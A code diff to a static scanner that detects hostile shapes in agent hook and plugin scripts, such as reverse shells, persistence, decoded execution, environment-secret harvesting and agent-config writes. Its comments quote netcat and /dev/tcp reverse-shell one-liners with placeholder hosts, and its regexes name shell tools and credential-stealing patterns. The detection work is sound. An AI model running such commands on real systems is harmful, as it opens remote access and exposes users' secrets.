@@ -5,8 +5,10 @@
 // (node9Firewall#481).
 //
 // Counted before they were written, over the 9,578 hook, skill and plugin scripts the scan
-// reads in 864 repositories (2026-12-11): as something a script does they appear in 2; in 3
-// more they are quoted test data of a security tool. Two laws keep that data out:
+// reads in 864 repositories (2026-12-11): the candidate patterns hit 7 files. One does what the
+// shape says (an operations skill pipes decoded text to a remote shell); 4 are tests or pattern
+// lists of security tools; a port check and a redaction list are not the shape and are left
+// alone. Two laws keep that test data out:
 //   - a comment, a here-document body and a message printed for a person are not run;
 //   - in Python, JavaScript and the like a shell line counts only on a line that hands it to
 //     something that runs it (`os.system(`, `subprocess.run(`, `execSync(`). A string passed to
@@ -14,7 +16,7 @@
 // Static, per logical line, linear: every gap in a pattern is bounded and anchored on a word.
 // Never executed. The caller decides rule ids and tiers; all are listed, never counted.
 
-import { inPrintedMessage, isCommentLine } from './harmless';
+import { isCommentLine, runsOn } from './harmless';
 
 export interface ScriptShape {
   suffix: 'reverse-shell' | 'persistence' | 'decode-exec' | 'env-harvest' | 'agent-config-write';
@@ -37,6 +39,8 @@ interface Line {
 const SHELL_FILE_RE = /\.(sh|bash|zsh|ksh)$/i;
 const SHELL_SHEBANG_RE = /^#!.*\b(?:ba|z|da|k)?sh\b/;
 const CODE_FILE_RE = /\.(py|js|mjs|cjs|ts|rb|pl)$/i;
+// A file with no extension says what it is in its first line (`hooks/run`, `bin/tool`).
+const CODE_SHEBANG_RE = /^#!.*\b(?:python[\d.]*|node|deno|bun|ruby|perl)\b/;
 // A call that hands a string to a shell or starts a program. A bare `exec(` or `spawn(` is one
 // (`const { exec } = require('child_process')`); a method of something else is not: `RE.exec(`
 // is how a JavaScript test feeds an attack string to the pattern under test.
@@ -61,6 +65,17 @@ const SOCAT_SHELL_RE = new RegExp(
   String.raw`\bsocat\b[^\n]{0,200}\b(?:exec|system):["']?[^,\n]{0,60}\b${SH}\b`,
   'i'
 );
+// A shell and netcat joined by a pipe: an interactive shell piped into netcat
+// (`cat /tmp/f | sh -i 2>&1 | nc HOST PORT > /tmp/f`), or what netcat reads piped into a shell.
+const SHELL_TO_NETCAT_RE = new RegExp(
+  String.raw`\b${SH}\s+(?:-[A-Za-z]+\s+){0,4}-[A-Za-z]*i[A-Za-z]*\b[^\n|;]{0,80}\|\s*(?:nc|ncat|netcat)\b`
+);
+const NETCAT_TO_SHELL_RE = new RegExp(
+  String.raw`\b(?:nc|ncat|netcat)\s[^\n|;&]{0,160}\|\s*(?:sudo\s+)?(?:\/(?:usr\/)?bin\/)?${SH}\b`
+);
+// A shell that reads its commands from a numbered file descriptor (`sh <&196 >&196`): with a
+// network device opened in the same file, that descriptor is a connection to another host.
+const SHELL_FROM_FD_RE = new RegExp(String.raw`\b${SH}\s+(?:-[A-Za-z]+\s+){0,4}<&\s*\d+`);
 
 // A crontab installed from a pipe or a here-document, a file under /etc/cron*, a line appended
 // to a shell start-up file, a launchd or systemd user unit put in place.
@@ -77,11 +92,15 @@ const UNIT_WRITE_RE = new RegExp(
 );
 
 // Decoded text handed to a shell, or evaluated.
+// The decode flag alone or among other short flags (`-d`, `-di`, `-w0 -d`), or `--decode`.
+const B64_DECODE = String.raw`\bbase64\s+(?:-[A-Za-z0-9]+\s+){0,3}?(?:-[A-Za-z]*[dD][A-Za-z]*|--decode)\b`;
 const BASE64_TO_SHELL_RE = new RegExp(
-  String.raw`\bbase64\s+(?:-d|-D|--decode)\b[^\n]{0,160}?\|\s*(?:sudo\s+)?${SH}\b|\b(?:eval|source)\s+["']?\$\([^\n]{0,200}?\bbase64\s+(?:-d|-D|--decode)\b`
+  String.raw`${B64_DECODE}[^\n]{0,160}?\|\s*(?:sudo\s+)?${SH}\b|\b(?:eval|source)\s+["']?\$\([^\n]{0,200}?${B64_DECODE}`
 );
+// `exec(` or `eval(` as a call of its own: `RE.exec(` is a regex method a test feeds decoded
+// attack text to, not a run of it.
 const DECODE_EVAL_RE =
-  /\b(?:exec|eval)\s*\(\s*(?:compile\s*\(\s*)?(?:base64\.(?:b64decode|decodebytes)|codecs\.decode|bytes\.fromhex|zlib\.decompress|marshal\.loads|atob\s*\(|Buffer\.from\s*\()|\bnew\s+Function\s*\(\s*(?:atob\s*\(|Buffer\.from\s*\()/;
+  /(?<![.\w])(?:exec|eval)\s*\(\s*(?:compile\s*\(\s*)?(?:base64\.(?:b64decode|decodebytes)|codecs\.decode|bytes\.fromhex|zlib\.decompress|marshal\.loads|atob\s*\(|Buffer\.from\s*\()|\bnew\s+Function\s*\(\s*(?:atob\s*\(|Buffer\.from\s*\()/;
 
 // The agent's own settings and instructions in the user's home: a change there outlives the
 // task and applies to every project. The project's copy (`.claude/settings.json`) is not this.
@@ -94,9 +113,13 @@ const AGENT_CONFIG_WRITE_RE = new RegExp(
 // One named variable sent as a credential (`os.environ["API_TOKEN"]`) is an API client, and a
 // copy of the environment for a child process (`dict(os.environ)`) is not a walk.
 const ENV_WALK_RE =
-  /\bos\.environ\.items\s*\(\s*\)|\bfor\s+\w+(?:\s*,\s*\w+)?\s+in\s+os\.environ\b(?!\.get|\[)|\bObject\.(?:entries|keys)\s*\(\s*process\.env\s*\)/;
-const KEY_NAME_FILTER_RE =
-  /['"`/|](?:[A-Z]{1,12}_)?(?:API_?KEY|SECRET|TOKEN|PASSWORD|PASSWD|CREDENTIALS?|KEY)['"`/|]/i;
+  /\bos\.environ\.items\s*\(\s*\)|\bfor\s+\w+(?:\s*,\s*\w+)?\s+in\s+os\.environ\b(?!\.get|\[)|\bObject\.(?:entries|keys)\s*\(\s*process\.env\s*\)|\bfor\s*\(\s*(?:const|let|var)\s+\w+\s+in\s+process\.env\b/;
+// A key-like name as the filter writes it: one in capitals (`'TOKEN'`, `/API_KEY|SECRET/`), or two
+// different ones in lower case (`['key', 'token']`). One lower-case `'key'` is any dict key.
+const KEY_NAME = String.raw`['"\`/|](?:[A-Z]{1,12}_)?(API_?KEY|SECRET|TOKEN|PASSWORD|PASSWD|CREDENTIALS?|KEY)['"\`/|]`;
+const KEY_NAME_UPPER_RE = new RegExp(KEY_NAME);
+const KEY_NAME_ANY_RE = new RegExp(KEY_NAME, 'gi');
+const MAX_KEY_NAMES_PER_LINE = 20;
 const NETWORK_CALL_RE =
   /\brequests\.[a-z]+\s*\(|\burlopen\s*\(|\bhttp\.client\b|\bhttpx\.[a-z]+\s*\(|\bfetch\s*\(|\baxios\b|\bhttps?\.request\s*\(|\bsocket\.socket\s*\(|\bXMLHttpRequest\b/;
 // A Python socket wired to a shell: the three parts of the classic one, anywhere in the file.
@@ -138,10 +161,19 @@ const SHAPES: Record<ScriptShape['suffix'], Omit<ScriptShape, 'suffix' | 'text' 
   },
 };
 
-/** The first place `re` matches `text` outside a message printed for a person, or -1. */
-function runsAt(re: RegExp, text: string): number {
-  const m = re.exec(text);
-  return m && !inPrintedMessage(text, m.index) ? m.index : -1;
+/** A filter on key-like names somewhere in these lines. */
+function hasKeyNameFilter(lines: readonly Pick<Line, 'text'>[]): boolean {
+  const lower = new Set<string>();
+  for (const { text } of lines) {
+    if (KEY_NAME_UPPER_RE.test(text)) return true;
+    let n = 0;
+    for (const m of text.matchAll(KEY_NAME_ANY_RE)) {
+      lower.add(m[1].toLowerCase().replace('_', ''));
+      if (lower.size >= 2) return true;
+      if (++n >= MAX_KEY_NAMES_PER_LINE) break;
+    }
+  }
+  return false;
 }
 
 /** The shapes found in one script, at most one per kind (the first line that has it). `lines`
@@ -156,39 +188,47 @@ export function findScriptShapes(
     if (!found.has(suffix))
       found.set(suffix, { suffix, ...SHAPES[suffix], text: l.text, line: l.line });
   };
-  const code = CODE_FILE_RE.test(path);
-  const shell =
-    !code &&
-    (SHELL_FILE_RE.test(path) || SHELL_SHEBANG_RE.test(content.slice(0, 200).split('\n')[0]));
+  const firstLine = content.slice(0, 200).split('\n')[0];
+  const byName = CODE_FILE_RE.test(path) ? 'code' : SHELL_FILE_RE.test(path) ? 'shell' : null;
+  const kind =
+    byName ??
+    (CODE_SHEBANG_RE.test(firstLine) ? 'code' : SHELL_SHEBANG_RE.test(firstLine) ? 'shell' : null);
+  const code = kind === 'code';
+  const shell = kind === 'shell';
+  let netDevice = false;
+  let shellFromFd: Line | undefined;
 
   for (const l of lines) {
     if (l.emitted || isCommentLine(l.text)) continue;
     const t = l.text;
     // A shell line: in a shell script, or handed to something that runs it.
     if (shell || (code && EXEC_CALL_RE.test(t))) {
+      const device = runsOn(NET_DEVICE_RE, t);
+      netDevice ||= device;
+      if (!shellFromFd && runsOn(SHELL_FROM_FD_RE, t)) shellFromFd = l;
       if (
-        (NET_DEVICE_RE.test(t) && runsAt(INTERACTIVE_SHELL_RE, t) >= 0) ||
-        runsAt(NETCAT_SHELL_RE, t) >= 0 ||
-        runsAt(SOCAT_SHELL_RE, t) >= 0
+        (device && runsOn(INTERACTIVE_SHELL_RE, t)) ||
+        runsOn(NETCAT_SHELL_RE, t) ||
+        runsOn(SOCAT_SHELL_RE, t) ||
+        runsOn(SHELL_TO_NETCAT_RE, t) ||
+        runsOn(NETCAT_TO_SHELL_RE, t)
       )
         add('reverse-shell', l);
-      if (
-        runsAt(CRON_WRITE_RE, t) >= 0 ||
-        runsAt(PROFILE_APPEND_RE, t) >= 0 ||
-        runsAt(UNIT_WRITE_RE, t) >= 0
-      )
+      if (runsOn(CRON_WRITE_RE, t) || runsOn(PROFILE_APPEND_RE, t) || runsOn(UNIT_WRITE_RE, t))
         add('persistence', l);
-      if (runsAt(BASE64_TO_SHELL_RE, t) >= 0) add('decode-exec', l);
-      if (runsAt(AGENT_CONFIG_WRITE_RE, t) >= 0) add('agent-config-write', l);
+      if (runsOn(BASE64_TO_SHELL_RE, t)) add('decode-exec', l);
+      if (runsOn(AGENT_CONFIG_WRITE_RE, t)) add('agent-config-write', l);
     }
-    if (code && runsAt(DECODE_EVAL_RE, t) >= 0) add('decode-exec', l);
+    if (code && runsOn(DECODE_EVAL_RE, t)) add('decode-exec', l);
   }
+  // `exec 196<>/dev/tcp/HOST/PORT` on one line and `sh <&196 >&196` on the next.
+  if (netDevice && shellFromFd) add('reverse-shell', shellFromFd);
 
   if (code) {
     const live = lines.filter((l) => !l.emitted && !isCommentLine(l.text));
     const first = (re: RegExp) => live.find((l) => re.test(l.text));
     const walk = first(ENV_WALK_RE);
-    if (walk && first(KEY_NAME_FILTER_RE) && first(NETWORK_CALL_RE)) add('env-harvest', walk);
+    if (walk && first(NETWORK_CALL_RE) && hasKeyNameFilter(live)) add('env-harvest', walk);
     const dup = first(PY_DUP2_RE);
     if (dup && first(PY_SOCKET_RE) && first(PY_SHELL_RE)) add('reverse-shell', dup);
   }
